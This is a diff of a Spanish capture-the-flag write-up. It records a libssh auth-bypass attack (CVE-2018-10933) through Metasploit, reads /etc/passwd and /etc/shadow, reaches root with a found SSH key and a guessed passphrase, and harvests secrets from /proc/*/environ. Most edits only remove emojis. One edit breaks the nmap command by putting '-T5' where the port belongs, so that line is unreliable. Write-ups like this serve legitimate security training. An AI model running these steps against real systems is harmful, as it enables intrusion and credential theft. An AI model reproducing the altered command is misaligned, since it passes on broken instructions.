@@ -4,7 +4,7 @@
 
 ---
 
-## 📑 Índice
+## Índice
 
 1. [Reconocimiento — Escaneo de puertos](https://claude.ai/chat/6f51474e-b130-4974-877c-211050035acb#1-reconocimiento--escaneo-de-puertos)
 2. [Identificación de versión del servicio](https://claude.ai/chat/6f51474e-b130-4974-877c-211050035acb#2-identificaci%C3%B3n-de-versi%C3%B3n-del-servicio)
@@ -38,7 +38,7 @@ PORT     STATE SERVICE
 6022/tcp open  x11
 ```
 
-📌 Encontramos un único puerto abierto: **6022/tcp**.
+Encontramos un único puerto abierto: **6022/tcp**.
 
 ---
 
@@ -47,7 +47,7 @@ PORT     STATE SERVICE
 Ahora identificamos qué servicio y versión corre exactamente en ese puerto.
 
 ```bash
-sudo nmap -sV -p 6022 10.0.100.34
+sudo nmap -sV -p -T5 6022 10.0.100.34
 ```
 
 **Output:**
@@ -61,7 +61,7 @@ PORT     STATE SERVICE VERSION
 6022/tcp open  ssh     libssh 0.8.1 (protocol 2.0)
 ```
 
-📌 El servicio es **libssh 0.8.1**, no OpenSSH — dato clave para la siguiente fase.
+El servicio es **libssh 0.8.1**, no OpenSSH — dato clave para la siguiente fase.
 
 ---
 
@@ -69,7 +69,7 @@ PORT     STATE SERVICE VERSION
 
 Investigando la versión de libssh encontramos su CVE correspondiente:
 
-> ### 🔓 [CVE-2018-10933](https://ine.com/blog/libssh-auth-bypass-cve-2018-10933)
+> ### [CVE-2018-10933](https://ine.com/blog/libssh-auth-bypass-cve-2018-10933)
 > 
 > **Auth Bypass en libssh** — permite autenticarse como servidor sin credenciales válidas, aprovechando un fallo en la máquina de estados del protocolo de autenticación.
 
@@ -159,7 +159,7 @@ msf auxiliary(scanner/ssh/libssh_auth_bypass) > sessions -i 3
 $
 ```
 
-✅ Estamos dentro del sistema.
+Estamos dentro del sistema.
 
 ---
 
@@ -217,7 +217,7 @@ Debian-exim:x:107:108::/var/spool/exim4:/bin/false
 ETSCTF:x:1000:33:ETSCTF_3c01828ae9d09a381f4dcc205899c41e:/home/ETSCTF:/bin/bash
 ```
 
-🚩 **Flag 1:** `ETSCTF_3c01828ae9d09a381f4dcc205899c41e` 📂 _Ruta:_ `/etc/passwd` (campo GECOS del usuario `ETSCTF`)
+**Flag 1:** `ETSCTF_3c01828ae9d09a381f4dcc205899c41e` 📂 _Ruta:_ `/etc/passwd` (campo GECOS del usuario `ETSCTF`)
 
 ---
 
@@ -254,7 +254,7 @@ tcp    LISTEN     0      10        *:6022                *:*   users:(("ssh_serv
 tcp    LISTEN     0      4096   127.0.0.11:46357          *:*
 ```
 
-📌 Hay **otro servidor SSH corriendo como root** en `127.0.0.1:22`. Vamos a `.ssh` para revisar si hay una llave privada utilizable:
+Hay **otro servidor SSH corriendo como root** en `127.0.0.1:22`. Vamos a `.ssh` para revisar si hay una llave privada utilizable:
 
 ```bash
 $ cd .ssh
@@ -287,7 +287,7 @@ Linux flanders.echocity-f.com 6.1.0-50-amd64 #1 SMP PREEMPT_DYNAMIC Debian 6.1.1
 root@flanders:~#
 ```
 
-🔑 La passphrase se dedujo de la temática del reto (referencia a Ned Flanders — su frase característica): **`OkilyDokily`**
+La passphrase se dedujo de la temática del reto (referencia a Ned Flanders — su frase característica): **`OkilyDokily`**
 
 Con acceso root, listamos el directorio home:
 
@@ -299,7 +299,7 @@ root@flanders:~# ls
 ETSCTF_52c54a395c329657c8b0b653c5fecd6d
 ```
 
-🚩 **Flag 2:** `ETSCTF_52c54a395c329657c8b0b653c5fecd6d` 📂 _Ruta:_ `/root/ETSCTF_52c54a395c329657c8b0b653c5fecd6d`
+**Flag 2:** `ETSCTF_52c54a395c329657c8b0b653c5fecd6d` 📂 _Ruta:_ `/root/ETSCTF_52c54a395c329657c8b0b653c5fecd6d`
 
 ---
 
@@ -341,7 +341,7 @@ Debian-exim:!:18211:0:99999:7:::
 ETSCTF:ETSCTF_47f4c4969160730bc95c15df6ce1563d:18211:0:99999:7:::
 ```
 
-🚩 **Flag 3:** `ETSCTF_47f4c4969160730bc95c15df6ce1563d` 📂 _Ruta:_ `/etc/shadow` (campo de hash de contraseña del usuario `ETSCTF`)
+ **Flag 3:** `ETSCTF_47f4c4969160730bc95c15df6ce1563d` 📂 _Ruta:_ `/etc/shadow` (campo de hash de contraseña del usuario `ETSCTF`)
 
 ---
 
@@ -367,22 +367,22 @@ ETSCTF_FLAG=ETSCTF_af95062a3c690efeb2acdcd8b6b84cab
 ETSCTF_FLAG=ETSCTF_af95062a3c690efeb2acdcd8b6b84cab
 ```
 
-🚩 **Flag 4:** `ETSCTF_af95062a3c690efeb2acdcd8b6b84cab` 📂 _Ruta:_ variable de entorno `ETSCTF_FLAG` de un proceso en ejecución (`/proc/*/environ`)
+ **Flag 4:** `ETSCTF_af95062a3c690efeb2acdcd8b6b84cab` 📂 _Ruta:_ variable de entorno `ETSCTF_FLAG` de un proceso en ejecución (`/proc/*/environ`)
 
 ---
 
-## 🏁 Resumen de flags
+## Resumen de flags
 
-|#|Flag|Ubicación|
-|---|---|---|
-|1|`ETSCTF_3c01828ae9d09a381f4dcc205899c41e`|`/etc/passwd`|
-|2|`ETSCTF_52c54a395c329657c8b0b653c5fecd6d`|`/root/ETSCTF_*`|
-|3|`ETSCTF_47f4c4969160730bc95c15df6ce1563d`|`/etc/shadow`|
-|4|`ETSCTF_af95062a3c690efeb2acdcd8b6b84cab`|`strings /proc/*/environ \| grep ETSCTF`|
+| #   | Flag                                      | Ubicación                                |
+| --- | ----------------------------------------- | ---------------------------------------- |
+| 1   | `ETSCTF_3c01828ae9d09a381f4dcc205899c41e` | `/etc/passwd`                            |
+| 2   | `ETSCTF_52c54a395c329657c8b0b653c5fecd6d` | `/root/ETSCTF_*`                         |
+| 3   | `ETSCTF_47f4c4969160730bc95c15df6ce1563d` | `/etc/shadow`                            |
+| 4   | `ETSCTF_af95062a3c690efeb2acdcd8b6b84cab` | `strings /proc/*/environ \| grep ETSCTF` |
 
 ---
 
-## 🧠 Resumen técnico
+## Resumen técnico
 
 |Fase|Herramienta|Hallazgo clave|
 |---|---|---|
